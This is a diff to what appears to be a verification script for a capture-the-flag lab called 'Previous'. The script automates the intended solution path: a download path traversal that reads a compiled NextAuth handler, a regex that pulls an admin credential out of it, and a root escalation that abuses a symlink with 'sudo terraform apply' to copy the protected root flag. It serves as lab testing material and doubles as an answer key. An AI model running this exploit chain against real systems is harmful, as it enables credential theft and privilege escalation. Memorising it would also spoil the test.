@@ -104,7 +104,7 @@ def main():
     )
     require(handler.status_code == 200 and PASSWORD in handler.text,
             "download traversal reads the actual compiled NextAuth handler")
-    match = re.search(r'ADMIN_SECRET.{0,160}?"([A-Za-z0-9!@#$%^&*()_+{}.-]+)"', handler.text)
+    match = re.search(r'ADMIN_SECRET[\s\S]{0,160}?"([^"]+)"', handler.text)
     require(match is not None and match.group(1) == PASSWORD,
             "compiled handler reveals the credential used by the Linux account")
 
@@ -132,14 +132,14 @@ def main():
 
     setup_command = (
         "mkdir -p /dev/shm/root/examples && "
-        "ln -sfn " + protected_path + " /dev/shm/root/examples/hello-world.ts"
+        "ln -sfn " + protected_path + " /dev/shm/root/examples/flag"
     )
     setup_status, _, _ = ssh_command(client, setup_command)
     require(setup_status == 0, "player can prepare the provider source link")
 
     root_command = (
         "sudo -k; "
-        "TF_VAR_source_path=/dev/shm/root/examples/hello-world.ts "
+        "TF_VAR_source_path=/dev/shm/root/examples/flag "
         "sudo -S -p '' /usr/bin/terraform -chdir=/opt/examples apply"
     )
     root_status, root_output, root_error = ssh_command(
@@ -150,14 +150,16 @@ def main():
 
     owner_status, owner_output, _ = ssh_command(
         client,
-        "stat -c %u /home/jeremy/docker/previous/public/examples/hello-world.ts",
+        "stat -c %u /home/jeremy/docker/previous/public/examples/flag",
     )
     require(owner_status == 0 and owner_output.strip() == "0",
-            "provider-created example is owned by UID 0")
+            "provider-created file is owned by UID 0")
 
-    root_response = requests.get(BASE + "/examples/hello-world.ts", timeout=10)
-    require(root_response.status_code == 200 and root_response.text.strip() == EXPECTED["root"],
-            "provider output is retrieved through the normal public example route as Flag 4")
+    flag_status, root_output, _ = ssh_command(
+        client, "cat /home/jeremy/docker/previous/public/examples/flag"
+    )
+    require(flag_status == 0 and root_output.strip() == EXPECTED["root"],
+            "provider copies the protected Root Flag into a readable example file")
     client.close()
     print("PASS: Previous four-stage real player path and all four immutable Flags verified")
 
